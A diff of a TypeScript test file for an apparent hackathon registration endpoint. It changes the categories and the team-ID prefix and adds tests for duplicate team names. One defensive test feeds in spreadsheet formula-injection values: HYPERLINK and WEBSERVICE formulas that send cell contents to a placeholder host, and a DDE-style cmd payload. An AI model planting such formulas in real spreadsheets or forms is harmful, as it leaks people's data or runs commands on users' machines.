@@ -3,7 +3,7 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { handle, MAX_PER_WINDOW, type Deps } from '../api/register.ts';
-import { validate, safeCell, clean, COLUMNS } from '../src/lib/registration.ts';
+import { validate, safeCell, clean, teamKey, COLUMNS } from '../src/lib/registration.ts';
 
 const OPEN = new Date('2026-12-22T10:00:00+05:30');
 const FLOW = 'https://flow.example/trigger?sig=secret';
@@ -15,7 +15,7 @@ function good(over: Record<string, unknown> = {}) {
   return {
     turnstileToken: 'token-ok',
     website: '',
-    team: { name: 'Night Owls', size: '3', category: 'Physical AI', fromUai: 'No', university: 'Example Institute', city: 'Pune', food: 'Yes' },
+    team: { name: 'Night Owls', size: '3', category: 'Inclusive India', fromUai: 'No', university: 'Example Institute', city: 'Pune', food: 'Yes' },
     people: [person(1), person(2), person(3)],
     heardFrom: 'Instagram',
     consent: { shareDetails: true, adults: true },
@@ -57,7 +57,7 @@ test('a normal team registers and the flow gets a clean 14-column row', async ()
   const res = await handle(req(good()), d);
   const out = await res.json();
   assert.equal(res.status, 200);
-  assert.match(out.teamId, /^HK3-[2-9A-HJ-NP-Z]{6}$/);
+  assert.match(out.teamId, /^HK2-[2-9A-HJ-NP-Z]{6}$/);
   assert.equal(d.sent.length, 1);
   const row = d.sent[0] as Record<string, string>;
   assert.deepEqual(Object.keys(row), [...COLUMNS]);
@@ -76,7 +76,7 @@ test('the flow link is never in the response', async () => {
 test('spreadsheet formulas are defused in every field', async () => {
   const d = deps();
   const evil = good({
-    team: { name: '=HYPERLINK("http://x/?"&J2,"Open")', size: '2', category: 'Physical AI', fromUai: 'No', university: '=WEBSERVICE("http://x/"&I2)', city: '+Pune', food: 'No' },
+    team: { name: '=HYPERLINK("http://x/?"&J2,"Open")', size: '2', category: 'Inclusive India', fromUai: 'No', university: '=WEBSERVICE("http://x/"&I2)', city: '+Pune', food: 'No' },
     people: [person(1, { name: '@SUM(9*9) Ravi', course: '-2+3' }), person(2, { name: '＝cmd|calc' })],
   });
   const res = await handle(req(evil), d);
@@ -115,7 +115,7 @@ test('a busy campus network is not blocked, but a flood from one network is cut 
   const d = deps();
   const codes: number[] = [];
   for (let i = 0; i < MAX_PER_WINDOW + 5; i++) {
-    const b = good({ people: [person(10 * i + 1), person(10 * i + 2), person(10 * i + 3)] });
+    const b = good({ team: { ...good().team, name: `Team ${i}` }, people: [person(10 * i + 1), person(10 * i + 2), person(10 * i + 3)] });
     codes.push((await handle(req(b), d)).status);
   }
   assert.ok(codes.slice(0, MAX_PER_WINDOW).every((c) => c === 200), 'first 60 teams from one Wi-Fi all register');
@@ -148,6 +148,9 @@ test('field rules: sizes, allowed values, formats, duplicates, consent', () => {
   assert.equal(status(bad({ team: { ...good().team, size: '99' } })), 400);
   assert.equal(status(bad({ team: { ...good().team, size: '1' } })), 400);
   assert.equal(status(bad({ team: { ...good().team, category: 'anything' } })), 400);
+  assert.equal(status(bad({ team: { ...good().team, category: 'Not sure yet' } })), 400, '"Not sure yet" is no longer an option');
+  assert.equal(status(bad({ team: { ...good().team, category: 'Physical AI' } })), 400, 'old categories are refused');
+  for (const theme of ['Inclusive India', 'Safe India', 'Smarter India']) assert.equal(status(bad({ team: { ...good().team, category: theme } })), 200, theme);
   assert.equal(status(bad({ team: { ...good().team, name: 'x'.repeat(41) } })), 400);
   assert.equal(status(bad({ people: [person(1), person(2)] })), 400); // 3 declared, 2 given
   assert.equal(status(bad({ people: [person(1, { email: 'not-an-email' }), person(2), person(3)] })), 400);
@@ -168,4 +171,26 @@ test('clean() strips control and invisible characters and line breaks', () => {
   assert.equal(clean(42), '');
   assert.equal(safeCell('-5'), "'-5");
   assert.equal(safeCell('Ravi'), 'Ravi');
+});
+
+test('team names: capitals, spaces and punctuation do not make a name different', () => {
+  assert.equal(teamKey('Night Owls'), teamKey('  night   OWLS '));
+  assert.equal(teamKey('Night Owls'), teamKey('Night-Owls!'));
+  assert.equal(teamKey('Night Owls'), teamKey('NightOwls'));
+  assert.notEqual(teamKey('Night Owls'), teamKey('Night Owls 2'));
+  assert.equal(teamKey('टीम हॉक'), teamKey('टीम  हॉक'), 'works for other scripts too');
+  const status = (r: ReturnType<typeof validate>) => ('status' in r ? r.status : 200);
+  assert.equal(status(validate(good({ team: { ...good().team, name: '!!' } }), OPEN)), 400, 'a name with no letters or numbers is refused');
+});
+
+test('direct path (no store): a team name that is already taken is refused, with the field named', async () => {
+  const d = deps();
+  assert.equal((await handle(req(good()), d)).status, 200);
+  const other = good({ people: [person(11), person(12), person(13)], team: { ...good().team, name: 'NIGHT-owls!!' } });
+  const res = await handle(req(other, { 'x-forwarded-for': '9.9.9.9' }), d);
+  const out = await res.json();
+  assert.equal(res.status, 409);
+  assert.equal(out.field, 'teamName');
+  assert.match(out.error, /choose a different team name/i);
+  assert.equal(d.sent.length, 1, 'nothing extra reached the flow');
 });
